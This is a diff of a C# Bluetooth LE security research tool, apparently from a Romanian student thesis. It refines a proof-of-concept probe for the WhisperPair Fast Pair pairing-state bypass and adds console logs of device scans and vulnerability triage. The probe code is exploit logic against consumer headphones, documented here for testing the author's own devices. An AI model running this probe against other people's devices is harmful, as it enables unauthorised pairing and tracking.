@@ -576,7 +576,7 @@ public static class KeyBasedPairingProber
         BluetoothDeviceRecord record,
         int timeoutSeconds = 15,
         int maxRetries = 3,
-        int responseTimeoutSeconds = 5,
+        int responseTimeoutSeconds = 12,
         CancellationToken ct = default)
     {
         var result = new WhisperPairResult { TargetMac = record.MacAddress };
@@ -679,6 +679,10 @@ public static class KeyBasedPairingProber
                 return result;
             }
 
+            Console.WriteLine("  -> [WHISPER-POC] Caracteristici 0xFE2C (diagnostic):");
+            foreach (var ch in charsResult.Characteristics)
+                Console.WriteLine($"     {ch.Uuid} | {ch.CharacteristicProperties}");
+
             var characteristic = charsResult.Characteristics.FirstOrDefault(c =>
                 c.Uuid.ToString().Contains(KeyBasedPairingUuid, StringComparison.OrdinalIgnoreCase)) ??
                 charsResult.Characteristics.FirstOrDefault(c =>
@@ -694,14 +698,24 @@ public static class KeyBasedPairingProber
             bool canWrite =
                 characteristic.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Write) ||
                 characteristic.CharacteristicProperties.HasFlag(GattCharacteristicProperties.WriteWithoutResponse);
-            bool canNotify =
-                characteristic.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Notify) ||
-                characteristic.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Indicate);
 
-            if (!canWrite || !canNotify)
+            if (!canWrite)
             {
-                result.Evidence = $"Caracteristica {characteristic.Uuid} nu permite scriere + notificare " +
-                                  $"(write={canWrite}, notify={canNotify}).";
+                result.Evidence = $"Caracteristica {characteristic.Uuid} nu permite scriere " +
+                                  $"({characteristic.CharacteristicProperties}).";
+                return result;
+            }
+
+            // Abonează TOATE caracteristicile cu Notify/Indicate din 0xFE2C.
+            // Răspunsul KBP ar trebui să vină pe 0xFE2C1234, dar diagnosticăm și
+            // cazul în care firmware-ul trimite pe altă caracteristică.
+            var notifyCharacteristics = charsResult.Characteristics.Where(c =>
+                c.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Notify) ||
+                c.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Indicate)).ToList();
+
+            if (notifyCharacteristics.Count == 0)
+            {
+                result.Evidence = "Nicio caracteristică 0xFE2C nu suportă Notify/Indicate.";
                 return result;
             }
 
@@ -714,8 +728,8 @@ public static class KeyBasedPairingProber
                 {
                     byte[] payload = args.CharacteristicValue.ToArray();
                     string hex = Convert.ToHexString(payload);
-                    result.Notifications.Add(hex);
-                    Console.WriteLine($"  -> [WHISPER-POC] Notificare ({payload.Length} octeți): {hex}");
+                    result.Notifications.Add($"{sender.Uuid}:{hex}");
+                    Console.WriteLine($"  -> [WHISPER-POC] Notificare pe {sender.Uuid} ({payload.Length} octeți): {hex}");
                     pending.TrySetResult(payload);
                 }
                 catch (Exception ex)
@@ -724,15 +738,29 @@ public static class KeyBasedPairingProber
                 }
             }
 
-            characteristic.ValueChanged += OnValueChanged;
+            var subscribed = new List<GattCharacteristic>();
             try
             {
-                var cccd = await characteristic.WriteClientCharacteristicConfigurationDescriptorAsync(
-                    GattClientCharacteristicConfigurationDescriptorValue.Notify);
-
-                if (cccd != GattCommunicationStatus.Success)
+                foreach (var ch in notifyCharacteristics)
                 {
-                    result.Evidence = $"Activarea notificărilor pe 0xFE2C1234 a eșuat: {cccd}";
+                    var mode = ch.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Notify)
+                        ? GattClientCharacteristicConfigurationDescriptorValue.Notify
+                        : GattClientCharacteristicConfigurationDescriptorValue.Indicate;
+
+                    var cccd = await ch.WriteClientCharacteristicConfigurationDescriptorAsync(mode);
+                    result.Attempts.Add($"CCCD {ch.Uuid} -> {mode}: {cccd}");
+                    Console.WriteLine($"  -> [WHISPER-POC] CCCD {ch.Uuid} -> {mode}: {cccd}");
+
+                    if (cccd == GattCommunicationStatus.Success)
+                    {
+                        ch.ValueChanged += OnValueChanged;
+                        subscribed.Add(ch);
+                    }
+                }
+
+                if (subscribed.Count == 0)
+                {
+                    result.Evidence = "Activarea Notify/Indicate a eșuat pe toate caracteristicile 0xFE2C.";
                     return result;
                 }
 
@@ -758,6 +786,13 @@ public static class KeyBasedPairingProber
                     {
                         writeStatus = await characteristic.WriteValueAsync(
                             request.AsBuffer(), GattWriteOption.WriteWithResponse);
+
+                        if (writeStatus != GattCommunicationStatus.Success)
+                        {
+                            result.Attempts.Add($"{strategy}: WithResponse refuzat ({writeStatus}); încerc WriteWithoutResponse");
+                            writeStatus = await characteristic.WriteValueAsync(
+                                request.AsBuffer(), GattWriteOption.WriteWithoutResponse);
+                        }
                     }
                     catch (Exception ex)
                     {
@@ -790,7 +825,7 @@ public static class KeyBasedPairingProber
                     result.BrEdrAddressObserved = ParseProviderAddress(response, sharedSecret);
                     result.Evidence = string.IsNullOrEmpty(result.BrEdrAddressObserved)
                         ? $"Providerul a răspuns la {strategy}, dar adresa BR/EDR nu a putut fi extrasă."
-                        : $"Providerul a răspuns la {strategy} fără pairing mode; adresă BR/EDR: {result.BrEdrAddressObserved}.";
+                        : $"Providerul a răspuns la {strategy}; adresă BR/EDR: {result.BrEdrAddressObserved}.";
                     Console.WriteLine($"  -> [!] {result.Evidence}");
                     break;
                 }
@@ -804,7 +839,8 @@ public static class KeyBasedPairingProber
             }
             finally
             {
-                characteristic.ValueChanged -= OnValueChanged;
+                foreach (var ch in subscribed)
+                    ch.ValueChanged -= OnValueChanged;
             }
         }
 
@@ -950,6 +986,20 @@ Prima comandă nu atinge Bluetooth-ul: tipărește `OK/FAIL` pentru fiecare veri
 - Lipsă răspuns după toate strategiile → `NOT` vulnerabil **în această configurație**, nu concluzie definitivă.
 
 ---
+
+### 5.6 Ajustări după testele din pairing mode
+
+Testul de control (căști în pairing mode, lumina albastră) a confirmat că dispozitivul primește scrierile, dar nu trimite notificare în 5 s. Pentru a elimina cauzele din codul nostru, sonda a fost modificată astfel:
+
+- afișează proprietățile tuturor caracteristicilor `0xFE2C` (`CharacteristicProperties`);
+- abonează **toate** caracteristicile cu `Notify` sau `Indicate`, nu doar `FE2C1234`, și loghează CCCD-ul fiecăreia;
+- fallback `WriteWithoutResponse` dacă `WriteWithResponse` e refuzat;
+- timeout răspuns mărit de la 5 s la **12 s**;
+- triajul rulează **intotdeauna** după PoC, ca `recon_targets.json` să reflecte starea curentă, nu pe cea de dinainte de sondare.
+
+Aceste modificări nu schimbă ținta și nu adaugă acțiuni suplimentare asupra dispozitivului.
+
+Observație din teste: adresa BLE se rotește (`F7C0...` → `DF54...` → `DBD6...`), iar valoarea raportată ca `FastPair_ModelID` diferă la fiecare rulare (`0x0A4000`, `0x084000`, `0x23C1A9`). Model ID-ul rămâne doar semnal de triaj, **nu** identitate stabilă; filtrul pe sufixul `2CE2AD64` este mai fiabil.
 
 ## COD
 
@@ -3021,7 +3071,7 @@ public class Program
                                         + "- se încearcă oricum, conform paperului.");
 
                         WhisperPairResult result = await KeyBasedPairingProber.ExecuteAsync(
-                            target, timeoutSeconds: 15, maxRetries: 3, responseTimeoutSeconds: 5);
+                            target, timeoutSeconds: 15, maxRetries: 3, responseTimeoutSeconds: 12);
 
                         target.LastScanMode = "Active(WhisperPoc)";
                         if (result.ProviderReplied)
@@ -3037,19 +3087,18 @@ public class Program
                     await historyStore.SaveAsync();
                     Console.WriteLine($"\n[WHISPER-POC] Finalizat: {confirmed}/{pocTargets.Count} răspunsuri pozitive.");
 
-                    if (confirmed > 0)
-                    {
-                        Console.WriteLine("\n[RECON] Triaj după PoC WhisperPair...");
-                        var reconEngine = ReconEngine.LoadFromFile(Path.Combine(baseDir, "vulnerabilities.json"));
-                        var updatedTargets = reconEngine.BuildTargets(filteredDevices);
-                        ReconEngine.PrintTriageSummary(updatedTargets);
+                    // Rulează întotdeauna, nu doar la confirmare: altfel JSON-ul rămâne
+                    // cu rezultatul triajului de dinainte de sondare.
+                    Console.WriteLine("\n[RECON] Triaj după PoC WhisperPair...");
+                    var reconEngine = ReconEngine.LoadFromFile(Path.Combine(baseDir, "vulnerabilities.json"));
+                    var updatedTargets = reconEngine.BuildTargets(filteredDevices);
+                    ReconEngine.PrintTriageSummary(updatedTargets);
 
-                        string targetsPath = Path.Combine(baseDir, "recon_targets.json");
-                        var candidates = updatedTargets.Where(t => t.Hypotheses.Count > 0).ToList();
-                        string targetsJson = JsonSerializer.Serialize(candidates, new JsonSerializerOptions { WriteIndented = true });
-                        await File.WriteAllTextAsync(targetsPath, targetsJson);
-                        Console.WriteLine($"[RECON] Candidati actualizati salvati in: {targetsPath}");
-                    }
+                    string targetsPath = Path.Combine(baseDir, "recon_targets.json");
+                    var candidates = updatedTargets.Where(t => t.Hypotheses.Count > 0).ToList();
+                    string targetsJson = JsonSerializer.Serialize(candidates, new JsonSerializerOptions { WriteIndented = true });
+                    await File.WriteAllTextAsync(targetsPath, targetsJson);
+                    Console.WriteLine($"[RECON] Candidati actualizati salvati in: {targetsPath}");
                 }
             }
         }
@@ -3098,6 +3147,145 @@ public static class NameHelper
 ## Testare aplicatie (OUTPUT)
 
 ```text
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet build
+Restore complete (0.8s)
+  alpha0.1 net10.0-windows10.0.19041.0 succeeded (3.0s) → bin\Debug\net10.0-windows10.0.19041.0\alpha0.1.dll
+
+Build succeeded in 4.2s
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --help
+Utilizare:
+  dotnet run -- [optiuni]
+
+Optiuni disponibile:
+  --help, -h               Afiseaza acest mesaj de ajutor si iese.
+  --scan=<secunde>         Durata scanarii pasive BLE (implicit: 8 secunde).
+  --no-scan                Sare peste scanarea BLE (analizeaza doar istoricul din devices_db.json).
+  --connect[=<filtru>]     Ruleaza triajul pasiv (ReconEngine) si salveaza candidatii in recon_targets.json.
+  --active-scan            Ruleaza sondarea activa GATT (enumera serviciile, citeste 0x180A si testeaza 0xFE2C) pe tintele conectabile.
+  --debug                  Afiseaza detalii suplimentare in timpul scanarii si filtrarii.
+
+Optiuni rezervate (parsate, dar inca nefolosite):
+  --fast, --no-prompt, --timeout=<sec>, --enum-timeout=<sec>
+
+Exemple:
+  dotnet run -- --help
+  dotnet run -- --scan=10 --debug
+  dotnet run -- --no-scan --connect=2CE2AD64
+  dotnet run -- --scan=6 --connect=2CE2AD64 --active-scan
+  dotnet run -- --no-scan --connect=D1D32CE2AD64 --active-scan
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- h
+[CONECTAT] Nu exista niciun dispozitiv Bluetooth conectat la laptop in acest moment.
+[LOOKUP] Bluetooth SIG incarcat: 4071 companii.
+[LOOKUP] OUI incarcat: 40765 prefixe.
+[DB] Istoric incarcat: 27 dispozitive.
+[INFO] Scanare pasivă BLE (WinRT). BR/EDR Inquiry nu este suportat nativ.
+^C
+D:\GoCrazy\Licenta\Lectura\alpha01>dotner run -- --scan --debug
+'dotner' is not recognized as an internal or external command,
+operable program or batch file.
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --scan --debug
+[EROARE] Argumente invalide:
+  - Opțiunea --scan necesită o valoare (ex: --scan=10).
+
+Utilizare:
+  dotnet run -- [optiuni]
+
+Optiuni disponibile:
+  --help, -h               Afiseaza acest mesaj de ajutor si iese.
+  --scan=<secunde>         Durata scanarii pasive BLE (implicit: 8 secunde).
+  --no-scan                Sare peste scanarea BLE (analizeaza doar istoricul din devices_db.json).
+  --connect[=<filtru>]     Ruleaza triajul pasiv (ReconEngine) si salveaza candidatii in recon_targets.json.
+  --active-scan            Ruleaza sondarea activa GATT (enumera serviciile, citeste 0x180A si testeaza 0xFE2C) pe tintele conectabile.
+  --debug                  Afiseaza detalii suplimentare in timpul scanarii si filtrarii.
+
+Optiuni rezervate (parsate, dar inca nefolosite):
+  --fast, --no-prompt, --timeout=<sec>, --enum-timeout=<sec>
+
+Exemple:
+  dotnet run -- --help
+  dotnet run -- --scan=10 --debug
+  dotnet run -- --no-scan --connect=2CE2AD64
+  dotnet run -- --scan=6 --connect=2CE2AD64 --active-scan
+  dotnet run -- --no-scan --connect=D1D32CE2AD64 --active-scan
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --scan=10 --debug
+[CONECTAT] Nu exista niciun dispozitiv Bluetooth conectat la laptop in acest moment.
+[LOOKUP] Bluetooth SIG incarcat: 4071 companii.
+[LOOKUP] OUI incarcat: 40765 prefixe.
+[DB] Istoric incarcat: 27 dispozitive.
+[INFO] Scanare pasivă BLE (WinRT). BR/EDR Inquiry nu este suportat nativ.
+[PASIV] (fara nume) (EBC76416B098) | -74 dBm | Random-Static
+[PASIV] (fara nume) (1CAF4A0EF819) | -80 dBm | Public
+[PASIV-SKIP] (fara nume) (434BCD813F67) | -81 dBm | Random-Resolvable(RPA)
+[PASIV] (fara nume) (A457A0DA601D) | -84 dBm | Public
+[PASIV] (fara nume) (F91D4274251E) | -85 dBm | Random-Static
+[PASIV] (fara nume) (E6393017B5CA) | -85 dBm | Random-Static
+[PASIV] (fara nume) (84C0EF472EB8) | -88 dBm | Public
+[PASIV] (fara nume) (C0238D60E55F) | -91 dBm | Public
+[PASIV] (fara nume) (4C57394A0193) | -95 dBm | Public
+[PASIV-SKIP] (fara nume) (476C883AFE9D) | -96 dBm | Random-Resolvable(RPA)
+[PASIV-SKIP] (fara nume) (77DEB1715380) | -98 dBm | Random-Resolvable(RPA)
+[DB] Salvat in D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\devices_db.json
+[PASIV] Finalizat in 10129 ms | observate: 11, persistate: 8, rotative ignorate: 3.
+[REZULTAT] Dispozitive in sesiune: 8 (afisate/analizate: 8)
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --no-scan --connect --debug
+[CONECTAT] Nu exista niciun dispozitiv Bluetooth conectat la laptop in acest moment.
+[LOOKUP] Bluetooth SIG incarcat: 4071 companii.
+[LOOKUP] OUI incarcat: 40765 prefixe.
+[DB] Istoric incarcat: 35 dispozitive.
+[DB] Salvat in D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\devices_db.json
+[PASIV] Finalizat in 89 ms | observate: 0, persistate: 0, rotative ignorate: 0.
+[REZULTAT] Dispozitive din istoric (--no-scan): 35 (afisate/analizate: 35)
+[RECON] Reguli incarcate: 9 din vulnerabilities.json
+
+=================================================================
+ REZULTAT TRIAJ PASIV (RECON): 4 candidati din 35 dispozitive
+=================================================================
+[TARGET] Philips TAT3509(BLE) (DDB52CE2AD64) | BLE (advertising pasiv) | RSSI: -37 dBm
+   -> [Probabil] Unauthenticated GATT Exposure or Weak Pairing Protection (CWE-287 / CWE-306)
+      Semnale: GATT accesibil (Success) fara pairing/bonding
+      Pas activ: Enumerare caracteristici GATT cu proprietati Read/Write fara criptare sau downgrade Just Works.
+   -> [Candidat] WhisperPair (Google Fast Pair Pairing-State Bypass) (CVE-2025-36911)
+      Semnale: Service UUID: 0000fe2c-0000-1000-8000-00805f9b34fb; Service UUID: FastPair_ModelID:0x024000; Google Fast Pair Model ID detectat: FastPair_ModelID:0x024000
+      Pas activ: Sondă activă GATT: Tentativă de citire a caracteristicilor din serviciul 0xFE2C fără ca dispozitivul să fie în mod de pairing. Succesul indică lipsa validării stării.
+[TARGET] Philips TAT3509(BLE) (D86C2CE2AD64) | BLE (advertising pasiv) | RSSI: -39 dBm
+   -> [Probabil] Unauthenticated GATT Exposure or Weak Pairing Protection (CWE-287 / CWE-306)
+      Semnale: GATT accesibil (Success) fara pairing/bonding
+      Pas activ: Enumerare caracteristici GATT cu proprietati Read/Write fara criptare sau downgrade Just Works.
+   -> [Candidat] WhisperPair (Google Fast Pair Pairing-State Bypass) (CVE-2025-36911)
+      Semnale: Service UUID: 0000fe2c-0000-1000-8000-00805f9b34fb; Service UUID: FastPair_ModelID:0x184000; Google Fast Pair Model ID detectat: FastPair_ModelID:0x184000
+      Pas activ: Sondă activă GATT: Tentativă de citire a caracteristicilor din serviciul 0xFE2C fără ca dispozitivul să fie în mod de pairing. Succesul indică lipsa validării stării.
+[TARGET] Philips TAT3509 (189C2C39063D) | BLE (advertising pasiv) | RSSI: -42 dBm
+   -> [Probabil] Unauthenticated GATT Exposure or Weak Pairing Protection (CWE-287 / CWE-306)
+      Semnale: GATT accesibil (Success) fara pairing/bonding
+      Pas activ: Enumerare caracteristici GATT cu proprietati Read/Write fara criptare sau downgrade Just Works.
+[TARGET] Hue Play (D18D72B9D9E9) | BLE (advertising pasiv) | RSSI: -93 dBm
+   -> [Probabil] Unauthenticated GATT Exposure or Weak Pairing Protection (CWE-287 / CWE-306)
+      Semnale: GATT accesibil (Success) fara pairing/bonding
+      Pas activ: Enumerare caracteristici GATT cu proprietati Read/Write fara criptare sau downgrade Just Works.
+=================================================================
+[RECON] Candidati salvati in: D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\recon_targets.json
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --no-scan --connect --debug
+[CONECTAT] Nu exista niciun dispozitiv Bluetooth conectat la laptop in acest moment.
+[LOOKUP] Bluetooth SIG incarcat: 4071 companii.
+[LOOKUP] OUI incarcat: 40765 prefixe.
+[DB] Salvat in D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\devices_db.json
+[PASIV] Finalizat in 90 ms | observate: 0, persistate: 0, rotative ignorate: 0.
+[REZULTAT] Dispozitive din istoric (--no-scan): 0 (afisate/analizate: 0)
+[RECON] Reguli incarcate: 9 din vulnerabilities.json
+
+=================================================================
+ REZULTAT TRIAJ PASIV (RECON): 0 candidati din 0 dispozitive
+=================================================================
+Niciun dispozitiv nu a declansat regulile din vulnerabilities.json.
+[RECON] Candidati salvati in: D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\recon_targets.json
+
 D:\GoCrazy\Licenta\Lectura\alpha01>dotnet build
 Restore complete (0.6s)
   alpha0.1 net10.0-windows10.0.19041.0 succeeded (0.3s) → bin\Debug\net10.0-windows10.0.19041.0\alpha0.1.dll
@@ -3198,4 +3386,371 @@ Niciun dispozitiv nu a declansat regulile din vulnerabilities.json.
 =================================================================
 Niciun dispozitiv nu a declansat regulile din vulnerabilities.json.
 [RECON] Candidati actualizati salvati in: D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\recon_targets.json
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet build
+Restore complete (0.6s)
+  alpha0.1 net10.0-windows10.0.19041.0 failed with 1 error(s) (2.2s)
+    D:\GoCrazy\Licenta\Lectura\alpha01\Program.cs(167,107): error CS0023: Operator '?' cannot be applied to operand of type 'bool'
+
+Build failed with 1 error(s) in 3.1s
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet build
+Restore complete (0.6s)
+  alpha0.1 net10.0-windows10.0.19041.0 succeeded (0.8s) → bin\Debug\net10.0-windows10.0.19041.0\alpha0.1.dll
+
+Build succeeded in 1.7s
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --help
+Utilizare:
+  dotnet run -- [optiuni]
+
+Optiuni disponibile:
+  --help, -h               Afiseaza acest mesaj de ajutor si iese.
+  --scan=<secunde>         Durata scanarii pasive BLE (implicit: 8 secunde).
+  --no-scan                Sare peste scanarea BLE (analizeaza doar istoricul din devices_db.json).
+  --connect[=<filtru>]     Ruleaza triajul pasiv (ReconEngine) si salveaza candidatii in recon_targets.json.
+  --active-scan            Ruleaza sondarea activa GATT (enumera serviciile, citeste 0x180A si testeaza 0xFE2C) pe tintele conectabile.
+  --whisper-poc[=<MAC>]    PoC WhisperPair (CVE-2025-36911): scrie Key-based Pairing si citeste raspunsul. DOAR pe dispozitive proprii; necesita filtru MAC.
+  --whisper-selftest       Ruleaza testele deterministe (builder/parser/AES) fara hardware Bluetooth.
+  --debug                  Afiseaza detalii suplimentare in timpul scanarii si filtrarii.
+
+Optiuni rezervate (parsate, dar inca nefolosite):
+  --fast, --no-prompt, --timeout=<sec>, --enum-timeout=<sec>
+
+Exemple:
+  dotnet run -- --help
+  dotnet run -- --scan=10 --debug
+  dotnet run -- --no-scan --connect=2CE2AD64
+  dotnet run -- --scan=6 --connect=2CE2AD64 --active-scan
+  dotnet run -- --no-scan --connect=D1D32CE2AD64 --active-scan
+  dotnet run -- --whisper-selftest
+  dotnet run -- --scan=10 --whisper-poc=C4022CE2AD64
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --whisper-selftest
+[WHISPER-POC] Teste deterministe (fără hardware Bluetooth):
+  OK   RAW.request.length
+  OK   RAW.type
+  OK   RAW.flags
+  OK   RAW.address
+  OK   RAW.salt.is.nonzero
+  OK   RAW.secret.padding
+  OK   RETRO.flags
+  OK   RETRO.seeker
+  OK   RETRO.secret.length
+  OK   EXT.flags
+  OK   parse.standard
+  OK   parse.extended
+  OK   parse.encrypted
+  OK   aes.nist.vector
+  OK   aes.roundtrip
+  OK   crypto.session.key
+[WHISPER-POC] 16/16 teste trecute.
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --scan=10 --debug
+[CONECTAT] Da, exista 1 dispozitiv(e) conectat(e) la laptop:
+ - [BR/EDR] Philips TAT3509 (Bluetooth#Bluetooth38:d5:7a:be:fc:58-18:9c:2c:e2:ad:64)
+[LOOKUP] Bluetooth SIG incarcat: 4071 companii.
+[LOOKUP] OUI incarcat: 40765 prefixe.
+[DB] Istoric incarcat: 10 dispozitive.
+[INFO] Scanare pasivă BLE (WinRT). BR/EDR Inquiry nu este suportat nativ.
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+  [DEBUG] Fast Pair Model ID detectat: 0x0A4000 pentru F7C02CE2AD64
+[PASIV] (fara nume) (189C2C39063D) | -42 dBm | Public
+[PASIV] (fara nume) (F7C02CE2AD64) | -44 dBm | Random-Static
+[PASIV] (fara nume) (DA6E35178469) | -73 dBm | Random-Static
+[PASIV] (fara nume) (1CAF4A0EF819) | -77 dBm | Public
+[PASIV] (fara nume) (E36F15EDC718) | -79 dBm | Random-Static
+[PASIV] (fara nume) (A457A0DA601D) | -88 dBm | Public
+[PASIV] (fara nume) (84C0EF472EB8) | -91 dBm | Public
+[PASIV] (fara nume) (4C57394A0193) | -91 dBm | Public
+[PASIV-SKIP] (fara nume) (7D31B24C43C8) | -93 dBm | Random-Resolvable(RPA)
+[PASIV] (fara nume) (C0238D60E55F) | -94 dBm | Public
+[PASIV-SKIP] (fara nume) (70B2C7513661) | -95 dBm | Random-Resolvable(RPA)
+[PASIV] (fara nume) (FD4B0CA86EE8) | -95 dBm | Random-Static
+[PASIV-SKIP] (fara nume) (5DE54A86DABC) | -96 dBm | Random-Resolvable(RPA)
+[PASIV] (fara nume) (543AD684961F) | -97 dBm | Public
+[PASIV] HwZ_fb013d24fe002b1b1c (00A050FC16DC) | -98 dBm | Public
+[PASIV-SKIP] (fara nume) (5F2B09270A89) | -99 dBm | Random-Resolvable(RPA)
+[DB] Salvat in D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\devices_db.json
+[PASIV] Finalizat in 10145 ms | observate: 16, persistate: 12, rotative ignorate: 4.
+[REZULTAT] Dispozitive in sesiune: 12 (afisate/analizate: 12)
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --no-scan --connect --debug
+[CONECTAT] Da, exista 1 dispozitiv(e) conectat(e) la laptop:
+ - [BR/EDR] Philips TAT3509 (Bluetooth#Bluetooth38:d5:7a:be:fc:58-18:9c:2c:e2:ad:64)
+[LOOKUP] Bluetooth SIG incarcat: 4071 companii.
+[LOOKUP] OUI incarcat: 40765 prefixe.
+[DB] Istoric incarcat: 16 dispozitive.
+[DB] Salvat in D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\devices_db.json
+[PASIV] Finalizat in 89 ms | observate: 0, persistate: 0, rotative ignorate: 0.
+[REZULTAT] Dispozitive din istoric (--no-scan): 16 (afisate/analizate: 16)
+[RECON] Reguli incarcate: 9 din vulnerabilities.json
+
+=================================================================
+ REZULTAT TRIAJ PASIV (RECON): 2 candidati din 16 dispozitive
+=================================================================
+[TARGET] (fara nume) (F7C02CE2AD64) | BLE (advertising pasiv) | RSSI: -44 dBm
+   -> [Candidat] WhisperPair (Google Fast Pair Pairing-State Bypass) (CVE-2025-36911)
+      Semnale: Service UUID: 0000fe2c-0000-1000-8000-00805f9b34fb; Service UUID: FastPair_ModelID:0x0A4000; Google Fast Pair Model ID detectat: FastPair_ModelID:0x0A4000
+      Pas activ: Sondă activă GATT: Tentativă de citire a caracteristicilor din serviciul 0xFE2C fără ca dispozitivul să fie în mod de pairing. Succesul indică lipsa validării stării.
+[TARGET] HwZ_fb013d24fe002b1b1c (00A050FC16DC) | BLE (advertising pasiv) | RSSI: -98 dBm
+   -> [NeevaluabilFaraTestActiv] Cypress PSoC4 BLE Stack 3.66 Vulnerability (CVE-2025-44557)
+      Semnale: Vendor/Chipset keyword: Cypress; Vendor/Chipset keyword: Infineon
+      Pas activ: Confirmare stiva BLE 3.66 si test activ de pairing SMP.
+   -> [NeevaluabilFaraTestActiv] SweynTooth BLE Link Layer & SMP Crashes / Bypass (CVE-2019-16336 / SweynTooth)
+      Semnale: Vendor/Chipset keyword: Cypress
+      Pas activ: Test activ LL/SMP malformat cu nRF52840 dongle (SweynTooth test suite) pe dispozitive BLE 4.0 - 5.0.
+=================================================================
+[RECON] Candidati salvati in: D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\recon_targets.json
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --help
+Utilizare:
+  dotnet run -- [optiuni]
+
+Optiuni disponibile:
+  --help, -h               Afiseaza acest mesaj de ajutor si iese.
+  --scan=<secunde>         Durata scanarii pasive BLE (implicit: 8 secunde).
+  --no-scan                Sare peste scanarea BLE (analizeaza doar istoricul din devices_db.json).
+  --connect[=<filtru>]     Ruleaza triajul pasiv (ReconEngine) si salveaza candidatii in recon_targets.json.
+  --active-scan            Ruleaza sondarea activa GATT (enumera serviciile, citeste 0x180A si testeaza 0xFE2C) pe tintele conectabile.
+  --whisper-poc[=<MAC>]    PoC WhisperPair (CVE-2025-36911): scrie Key-based Pairing si citeste raspunsul. DOAR pe dispozitive proprii; necesita filtru MAC.
+  --whisper-selftest       Ruleaza testele deterministe (builder/parser/AES) fara hardware Bluetooth.
+  --debug                  Afiseaza detalii suplimentare in timpul scanarii si filtrarii.
+
+Optiuni rezervate (parsate, dar inca nefolosite):
+  --fast, --no-prompt, --timeout=<sec>, --enum-timeout=<sec>
+
+Exemple:
+  dotnet run -- --help
+  dotnet run -- --scan=10 --debug
+  dotnet run -- --no-scan --connect=2CE2AD64
+  dotnet run -- --scan=6 --connect=2CE2AD64 --active-scan
+  dotnet run -- --no-scan --connect=D1D32CE2AD64 --active-scan
+  dotnet run -- --whisper-selftest
+  dotnet run -- --scan=10 --whisper-poc=C4022CE2AD64
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --no-scan --connect --active-scan --debug
+[CONECTAT] Da, exista 1 dispozitiv(e) conectat(e) la laptop:
+ - [BR/EDR] Philips TAT3509 (Bluetooth#Bluetooth38:d5:7a:be:fc:58-18:9c:2c:e2:ad:64)
+[LOOKUP] Bluetooth SIG incarcat: 4071 companii.
+[LOOKUP] OUI incarcat: 40765 prefixe.
+[DB] Istoric incarcat: 16 dispozitive.
+[DB] Salvat in D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\devices_db.json
+[PASIV] Finalizat in 92 ms | observate: 0, persistate: 0, rotative ignorate: 0.
+[REZULTAT] Dispozitive din istoric (--no-scan): 16 (afisate/analizate: 16)
+[RECON] Reguli incarcate: 9 din vulnerabilities.json
+
+=================================================================
+ REZULTAT TRIAJ PASIV (RECON): 2 candidati din 16 dispozitive
+=================================================================
+[TARGET] (fara nume) (F7C02CE2AD64) | BLE (advertising pasiv) | RSSI: -44 dBm
+   -> [Candidat] WhisperPair (Google Fast Pair Pairing-State Bypass) (CVE-2025-36911)
+      Semnale: Service UUID: 0000fe2c-0000-1000-8000-00805f9b34fb; Service UUID: FastPair_ModelID:0x0A4000; Google Fast Pair Model ID detectat: FastPair_ModelID:0x0A4000
